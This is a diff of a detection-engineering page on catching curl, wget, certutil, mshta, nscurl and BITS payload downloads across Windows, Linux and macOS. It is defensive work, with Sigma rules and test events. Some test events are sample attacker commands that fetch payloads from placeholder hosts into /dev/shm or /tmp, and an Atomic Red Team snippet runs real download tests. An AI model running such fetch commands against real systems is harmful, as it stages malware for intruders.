@@ -1,6 +1,6 @@
 # LOLBin downloads
 
-> Catch curl, mshta, certutil and BITS fetching payloads, by the connection they make as well as the command line an operator controls.
+> Catch curl, mshta, certutil and BITS fetching payloads on Windows, and curl and wget on Linux and macOS.
 
 Source: https://detection.studio/docs/deeper/lolbin-downloads
 
@@ -8,8 +8,20 @@ Source: https://detection.studio/docs/deeper/lolbin-downloads
 > 1. Alert when `certutil.exe`, `mshta.exe`, `curl.exe`, `regsvr32.exe` or `rundll32.exe` opens a connection to an address outside your own ranges (Sysmon event 3).
 > 2. For BITS, alert on BITS-Client event 3 from programs outside an allowlist, as [BITS jobs](https://detection.studio/docs/deeper/bits-jobs) sets out, instead of on `bitsadmin.exe`, because the download runs inside the BITS service whichever client asked for it.
 > 3. Keep the command-line rules as a cheap first layer, and exclude your own scripts by parent path in a [filter file](https://detection.studio/docs/filtering).
+> 4. On Linux, alert on `curl` or `wget` with a raw public IP or a `/dev/shm` path. On macOS, alert when `curl` saves to `/tmp` or `/Users/Shared`.
 
-## Downloads without a browser
+## Logs to collect
+
+| Log | Setting |
+| --- | --- |
+| Windows process creation | [Sysmon](https://detection.studio/docs/coverage/telemetry#sysmon) event 1, an EDR sensor, or Security 4688 with [command lines on](https://detection.studio/docs/coverage/telemetry#windows-audit-policy) |
+| Windows network connections | [Sysmon](https://detection.studio/docs/coverage/telemetry#sysmon) event 3, which is off by default, or an EDR sensor |
+| Linux process creation | Sysmon for Linux event 1, auditd `execve` rules, or an EDR sensor |
+| macOS process creation | An EDR sensor that reads Apple's Endpoint Security events |
+
+## Windows LOLBins
+
+### Downloads without a browser
 
 Once an operator has a shell, the next step is usually to fetch a second-stage tool. Doing it with a binary Windows already ships keeps them off the "new executable" alerts. Each of these tools shows you a different amount. `certutil` and `curl` make the connection themselves, `mshta` fetches and runs an HTA in one go, and `bitsadmin` or PowerShell's `Start-BitsTransfer` only queue a job that the BITS service runs later from `svchost.exe`.
 
@@ -23,11 +35,11 @@ Once an operator has a shell, the next step is usually to fetch a second-stage t
 
 The operator writes the command line, so every rule you write on it is a rule they can study and step around. The operating system makes the connection on their behalf, and the process name on it is much harder to change.
 
-## Common rule failures
+### Common rule failures
 
 This rule follows SigmaHQ's command-line rules for [bitsadmin](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_bitsadmin_download.yml) and [mshta](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_mshta_http.yml), folded into one and extended to `curl`.
 
-```sigma live exercise targets="splunk,esql@ecs_windows,kusto@microsoft_xdr" focus="11-14"
+```sigma live exercise focus="11-14"
 title: LOLBin downloads from a URL
 logsource:
   product: windows
@@ -57,13 +69,14 @@ level: medium
 
 The config file and the split string both get through, and an operator can produce endless variations of either. Before reading on, try to think of one field, outside the command line, that both of the missed downloads must produce.
 
-## How to fix it
+### How to fix it
 
-Both missed downloads still connect to `203.0.113.9`, and Sysmon event 3 records that connection with the `Image` that made it. Your fixed rule watches the connections instead of the arguments, which is the idea behind SigmaHQ's [Uncommon Network Connection Initiated By Certutil.EXE](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/network_connection/net_connection_win_certutil_initiated_connection.yml), widened to the other download-capable LOLBins and limited to addresses outside the private ranges.
+> [!SUCCESS]- Show the answer
+> Both missed downloads still connect to `203.0.113.9`, and Sysmon event 3 records that connection with the `Image` that made it. Your fixed rule watches the connections instead of the arguments, which is the idea behind SigmaHQ's [Uncommon Network Connection Initiated By Certutil.EXE](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/network_connection/net_connection_win_certutil_initiated_connection.yml), widened to the other download-capable LOLBins and limited to addresses outside the private ranges.
+>
+> If your monitoring agent runs `curl.exe` against a public status page every five minutes, the filter excludes `curl.exe` connections only when its parent is the agent, by full path. The last event is an operator who runs `curl.exe` from a shell, and it still fires.
 
-If your monitoring agent runs `curl.exe` against a public status page every five minutes, the filter excludes `curl.exe` connections only when its parent is the agent, by full path. The last event is an operator who runs `curl.exe` from a shell, and it still fires.
-
-```sigma live targets="splunk,esql@ecs_windows" focus="7-23"
+```sigma live focus="7-23"
 title: LOLBin connects to an external address
 id: 5a9d1e37-2c4b-4f8a-96e0-7b3c8d1f2e46
 logsource:
@@ -114,7 +127,7 @@ filter:
 
 Sysmon's network events do not carry `ParentImage` themselves. The filter only works where your pipeline enriches connections with the parent from event 1, as Defender for Endpoint does with `InitiatingProcessParentFileName` in `DeviceNetworkEvents`. Without that, exclude by the destination address instead and accept that an operator who finds the status page can reuse it.
 
-## Red team variations
+### Red team variations
 
 | Variation | Effect | What still catches it |
 | --- | --- | --- |
@@ -126,15 +139,112 @@ Sysmon's network events do not carry `ParentImage` themselves. The filter only w
 
 The renamed copy is the row to fix first. It is the cheapest move for the operator, and it breaks both rules at once. Sysmon event 3 carries only the `Image` path, and `OriginalFileName` is only on event 1, so a join on `ProcessGuid` between the two is the version that survives a rename, if your SIEM can run it cheaply.
 
-## Severity
+### Severity
 
 You should run the connection rule at high, since on a workstation `mshta.exe` or `rundll32.exe` reaching an external address is usually hostile, and `certutil.exe` outside revocation checks is close behind. `curl.exe` is noisier because developers use it. On developer machines you'll want to split it into its own rule at medium and leave the others at high.
+
+## Linux downloads
+
+`curl` and `wget` run on every Linux server all day, so the Windows approach of alerting on any external connection drowns you in package installs. An intruder's download differs from a build script's in its address, often a bare public IP, and in its destination, often `/dev/shm`, which is held in memory and empty after a reboot.
+
+```sigma live focus="7-20"
+title: curl or wget fetches from a raw IP or into shared memory
+id: 91e4c7b0-3a5f-4d1e-b682-0f7d5a2c8e63
+logsource:
+  product: linux
+  category: process_creation
+detection:
+  selection_img:
+    Image|endswith:
+      - '/curl'
+      - '/wget'
+  selection_ip:
+    CommandLine|re: '://[0-9]{1,3}[.][0-9]{1,3}[.][0-9]{1,3}[.][0-9]{1,3}[:/]'
+  filter_private:
+    CommandLine|re: '://(10[.]|127[.]|169[.]254[.]|192[.]168[.]|172[.](1[6-9]|2[0-9]|3[01])[.])'
+  selection_shm:
+    CommandLine|contains: '/dev/shm/'
+  condition: selection_img and ((selection_ip and not filter_private) or selection_shm)
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "An attacker fetches a miner from a raw IP address", "Image": "/usr/bin/wget", "ParentImage": "/usr/bin/bash", "CommandLine": "wget -q -O /var/tmp/.k http://203.0.113.9/k", "User": "www-data"},
+  {"_expect": true, "_note": "An attacker writes a payload into shared memory", "Image": "/usr/bin/curl", "ParentImage": "/usr/bin/dash", "CommandLine": "curl -s https://cdn.example.com/a -o /dev/shm/a", "User": "root"},
+  {"_expect": false, "_note": "A cloud agent reads the metadata service", "Image": "/usr/bin/curl", "ParentImage": "/usr/bin/bash", "CommandLine": "curl -s http://169.254.169.254/latest/meta-data/instance-id", "User": "root"},
+  {"_expect": false, "_note": "A health check polls Elasticsearch", "Image": "/usr/bin/curl", "ParentImage": "/usr/bin/bash", "CommandLine": "curl -s http://10.0.4.12:9200/_cluster/health", "User": "monitor"},
+  {"_expect": false, "_note": "A build script installs a repository key", "Image": "/usr/bin/curl", "ParentImage": "/usr/bin/bash", "CommandLine": "curl -fsSL https://download.example.com/linux/gpg -o /etc/apt/keyrings/example.asc", "User": "root"},
+  {"_expect": false, "_note": "Contoso servers fetch an exporter from the public mirror", "Image": "/usr/bin/wget", "ParentImage": "/usr/bin/bash", "CommandLine": "wget -q http://192.0.2.80/repo/node_exporter.tar.gz", "User": "root"}
+]
+```
+```yaml filter focus="8-9"
+title: Contoso package mirror
+logsource:
+  product: linux
+  category: process_creation
+filter:
+  rules:
+    - 91e4c7b0-3a5f-4d1e-b682-0f7d5a2c8e63 # curl or wget fetches from a raw IP or into shared memory
+  selection:
+    CommandLine: 'wget -q http://192.0.2.80/repo/node_exporter.tar.gz'
+  condition: not selection
+```
+
+An attacker who has read the rule can add a second, private URL to the same command and trip `filter_private`. They can also skip both tools, because bash opens a connection itself through `/dev/tcp`, as on the [reverse shells](https://detection.studio/docs/deeper/reverse-shells) page. Put an egress block on servers with no reason to reach the internet, and alert on every hit. Calls to `169.254.169.254` have [their own page](https://detection.studio/docs/deeper/metadata-credentials).
+
+## macOS downloads
+
+On a Mac the choice of `curl` does something extra for the attacker. Safari and Chrome mark a downloaded file with the `com.apple.quarantine` attribute, which is what makes Gatekeeper check it. `curl` doesn't set it, and [Unit 42](https://unit42.paloaltonetworks.com/gatekeeper-bypass-macos/) lists Shlayer, Bundlore and CoinTicker among the malware that uses `curl` for that reason. Apple's own `nscurl` downloads files as well.
+
+```sigma live focus="6-20"
+title: curl or nscurl writes to a shared folder on macOS
+logsource:
+  product: macos
+  category: process_creation
+detection:
+  selection_img:
+    Image|endswith:
+      - '/curl'
+      - '/nscurl'
+  selection_out:
+    CommandLine|contains:
+      - ' -o '
+      - ' --output '
+      - ' -dl '
+  selection_path:
+    CommandLine|contains:
+      - '/tmp/'
+      - '/Users/Shared/'
+  condition: all of selection_*
+level: medium
+```
+```json events
+[
+  {"_expect": true, "_note": "A stealer's loader saves its disk image", "Image": "/usr/bin/curl", "ParentImage": "/bin/zsh", "CommandLine": "curl -fsSL https://updates.example.com/u.dmg -o /tmp/k2f9.dmg", "User": "jdoe"},
+  {"_expect": true, "_note": "An attacker downloads with Apple's nscurl", "Image": "/usr/bin/nscurl", "ParentImage": "/bin/bash", "CommandLine": "nscurl -k https://updates.example.com/agent -o /Users/Shared/agent", "User": "jdoe"},
+  {"_expect": false, "_note": "Homebrew downloads into its own cache", "Image": "/usr/bin/curl", "ParentImage": "/bin/bash", "CommandLine": "curl --location --output /Users/jdoe/Library/Caches/Homebrew/downloads/jq.tar.gz https://ghcr.io/v2/homebrew/core/jq", "User": "jdoe"},
+  {"_expect": false, "_note": "A developer tests an API", "Image": "/usr/bin/curl", "ParentImage": "/bin/zsh", "CommandLine": "curl https://api.example.com/health", "User": "jdoe"}
+]
+```
+
+Expect hits from vendor install scripts that stage a package in `/tmp`. Filter those by exact command line, and pair the rule with the [ClickFix](https://detection.studio/docs/deeper/clickfix#macos-terminal-pastes) one, which catches a script that is piped into a shell and saves nothing.
 
 ## Hunting tips
 
 Your web proxy sees these downloads too, and the user agent gives the tool away. BITS jobs send `Microsoft BITS/` and a version, and `certutil` sends `CertUtil URL Agent`, which SigmaHQ matches in [Bitsadmin to Uncommon IP Server Address](https://github.com/SigmaHQ/sigma/blob/master/rules/web/proxy_generic/proxy_ua_bitsadmin_susp_ip.yml) and [Suspicious User Agent](https://github.com/SigmaHQ/sigma/blob/master/rules/web/proxy_generic/proxy_ua_susp.yml). The string comes from the binary's code, so a renamed `certutil.exe` should still send it. That makes the proxy rule a cheap backstop for the rename row above. The BITS rule only fires when the host ends in a digit, a crude but quiet way to find raw IP addresses.
 
 `certutil -urlcache` keeps its own cache. Each download gets a file under `AppData\LocalLow\Microsoft\CryptnetUrlCache\Content` and an entry under `MetaData` with the source URL, in each user's profile and in the system profile. When the command-line rule fires, you should collect both folders, as deleting the output file leaves the cache in place. Velociraptor's [`Windows.Forensics.CertUtil`](https://github.com/Velocidex/velociraptor/blob/master/artifacts/definitions/Windows/Forensics/CertUtil.yaml) artifact parses the metadata and ships an allowlist of OCSP and certificate hosts. MITRE's CAR-2021-05-007 adds that `-verifyctl` can write its download to the same `Content` folder under a hash name. Your `certutil` command-line rule should list `verifyctl` next to `urlcache`.
+
+## Testing with Atomic Red Team
+
+The first [Atomic Red Team test](https://detection.studio/docs/detection-as-code/deployment#run-one-atomic-by-hand) downloads a DLL from GitHub with `curl.exe`, and the second fetches a text file with `certutil.exe`. The network connection rule should alert on both. Without Sysmon event 3 or an equivalent, neither one shows up.
+
+```powershell
+$guid = '2b080b99-0deb-4d51-af0f-833d37c4ca6a',
+         'dd3b61dd-7bbc-48cd-ab51-49ad1a776df0'
+Invoke-AtomicTest T1105 -TestGuids $guid
+Invoke-AtomicTest T1105 -TestGuids $guid -Cleanup
+```
 
 ## Sigma rules on GitHub
 
@@ -147,6 +257,9 @@ Your web proxy sees these downloads too, and the user agent gives the tool away.
 | [Suspicious User Agent](https://github.com/SigmaHQ/sigma/blob/master/rules/web/proxy_generic/proxy_ua_susp.yml) | SigmaHQ/sigma | Proxy logs, a list of tool user agents that includes `CertUtil URL Agent` |
 | [Remote File Download Via Desktopimgdownldr Utility](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_desktopimgdownldr_remote_file_download.yml) | SigmaHQ/sigma | A lesser-known LOLBin that downloads through the lock screen image setting |
 | [CertUtil Downloading Malicious Binaries](https://github.com/mbabinski/Sigma-Rules/blob/main/2024_RedCanary_ThreatDetectionReport/technique_ingress_tools_transfer_certutil_download.yml) | mbabinski/Sigma-Rules | Red Canary's `urlcache` plus `split` pattern, experimental and set to low |
+| [Suspicious Download and Execute Pattern via Curl/Wget](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_curl_wget_exec_tmp.yml) | SigmaHQ/sigma | A `sh -c` line that calls `curl` or `wget` with a path in `/tmp` or `/dev/shm` |
+| [Download File To Potentially Suspicious Directory Via Wget](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_wget_download_suspicious_directory.yml) | SigmaHQ/sigma | `wget -O` into `/tmp`, at medium |
+| [File Download Via Nscurl - MacOS](https://github.com/SigmaHQ/sigma/blob/master/rules/macos/process_creation/proc_creation_macos_nscurl_usage.yml) | SigmaHQ/sigma | Any `nscurl` download on a Mac, at medium |
 
 ## References
 
@@ -159,3 +272,5 @@ Your web proxy sees these downloads too, and the user agent gives the tool away.
 - [Red Canary: Ingress Tool Transfer](https://redcanary.com/threat-detection-report/techniques/ingress-tool-transfer/)
 - [MITRE CAR: CertUtil Download With VerifyCtl and Split Arguments](https://github.com/mitre-attack/car/blob/master/analytics/CAR-2021-05-007.yaml)
 - [Velociraptor: Windows.Forensics.CertUtil artifact](https://github.com/Velocidex/velociraptor/blob/master/artifacts/definitions/Windows/Forensics/CertUtil.yaml)
+- [Unit 42: Gatekeeper bypass, uncovering weaknesses in a macOS security mechanism](https://unit42.paloaltonetworks.com/gatekeeper-bypass-macos/)
+- [Elastic: Payload downloaded by curl or wget and piped to an interpreter](https://github.com/elastic/detection-rules/blob/main/rules/linux/execution_payload_downloaded_by_curl_wget_and_piped_to_interpreter.toml)
